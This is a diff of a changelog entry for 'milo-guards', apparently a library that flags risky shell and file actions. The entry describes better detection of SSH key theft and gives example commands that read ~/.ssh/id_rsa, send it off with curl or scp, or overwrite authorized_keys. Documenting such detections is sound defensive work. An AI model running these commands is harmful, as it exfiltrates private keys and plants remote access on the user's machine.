@@ -6,6 +6,27 @@ a caller is here, what it changes inside a guard is in the commits.
 
 ## Unreleased
 
+- `milo-guards-core`, `milo-guards-shell` and `milo-guards-file`: protecting
+  a folder no longer hides the key in it
+  ([#383](https://github.com/camiloazula/milo-guards/issues/383)). With
+  `~/.ssh` among the `Paths::protected`, a path that is both protected and a
+  key or a credential of core's own keeps the finding it has without the
+  protection, beside the one the caller asked for. The file guard's write to
+  `~/.ssh/authorized_keys` is `write_protected` and `write_sensitive` (it was
+  `write_protected` alone), as a write to a path the caller protects and
+  names a secret is. The shell guard's `read_secret` and `send_secret` are
+  kept where they were lost: a pattern that climbs to the key (`cat
+  .*/.*/.ssh/id_rsa`, `curl -d @.*/.*/.ssh/id_rsa …`; `picks_secret` reads
+  such a reading under a protected folder as core's `named_secret` does), a
+  send by a name from a folder only known when it runs (`cd ~- && curl -T
+  .ssh/id_rsa …`), and a PowerShell or cmd path with a `:` that is no stream's
+  (`Get-Content FileSystem::C:\Users\me\.ssh\id_rsa`, `type
+  C:..\..\.ssh\id_rsa`, `type \\::1\C$\Users\me\.ssh\id_rsa`); and
+  `dd of=$X/.ssh/authorized_keys` is `overwrite` in the protected path's
+  words, not `wipe_disk`, as it is `overwrite` without the protection. A read
+  or a send of the key written out (`cat ~/.ssh/id_rsa`, `scp ~/.ssh/id_rsa
+  host:`, `curl -T ~/.ssh/id_rsa …`) was kept already. No everyday answer
+  moves.
 - `milo-guards-shell`: a script PowerShell runs by its path from outside
   the workspace is no longer `safe`
   ([#390](https://github.com/camiloazula/milo-guards/issues/390)). `. C:\evil.ps1`
